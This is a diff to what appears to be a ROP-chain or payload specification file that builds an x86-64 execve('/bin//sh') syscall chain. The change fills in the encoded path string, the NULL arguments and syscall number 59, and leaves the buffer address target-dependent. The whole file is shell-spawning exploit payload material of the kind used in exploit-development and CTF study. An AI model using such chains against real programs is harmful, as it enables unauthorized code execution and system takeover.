@@ -1,21 +1,23 @@
 ; execve("/bin//sh", NULL, NULL) via a direct syscall -> execve is syscall #59
 ; (0x3b) on x86-64. SysV syscall convention: nr=rax, args=rdi, rsi, rdx.
 
-; '//bin/sh\0' setup: write the path string into a writable buffer
-lc(REG1)         ; REG1 <- "/bin//sh"  (8 bytes)
-lc(REG2)         ; REG2 <- &buf
-st(REG2, REG1)   ; [buf] <- "/bin//sh"
+; '//bin/sh\0' setup: write the path string into a writable buffer.
+; The lc() constants (second argument) are only used by --output-payload; &buf
+; is target-dependent, so those lc() are left blank (payload shows <SET VALUE>).
+lc(REG1, 0x68732f2f6e69622f)   ; REG1 <- "/bin//sh"  (8 bytes, little-endian)
+lc(REG2)                       ; REG2 <- &buf
+st(REG2, REG1)                 ; [buf] <- "/bin//sh"
 free(REG1)
 free(REG2)
-lc(REG1)         ; REG1 <- 0           (NUL terminator qword)
-lc(REG2)         ; REG2 <- &buf+8
-st(REG2, REG1)   ; [buf+8] <- 0
+lc(REG1, 0)                    ; REG1 <- 0           (NUL terminator qword)
+lc(REG2)                       ; REG2 <- &buf+8
+st(REG2, REG1)                 ; [buf+8] <- 0
 free(REG1)
 free(REG2)
 
 ; syscall arguments
-lc(rdi)          ; rdi <- &buf     path
-lc(rsi)          ; rsi <- 0        argv = NULL
-lc(rdx)          ; rdx <- 0        envp = NULL
-lc(rax)          ; rax <- 59       execve
+lc(rdi)                        ; rdi <- &buf     path
+lc(rsi, 0)                     ; rsi <- 0        argv = NULL
+lc(rdx, 0)                     ; rdx <- 0        envp = NULL
+lc(rax, 59)                    ; rax <- 59       execve
 raw([syscall], [], [], [rdi, rsi, rdx, rax])
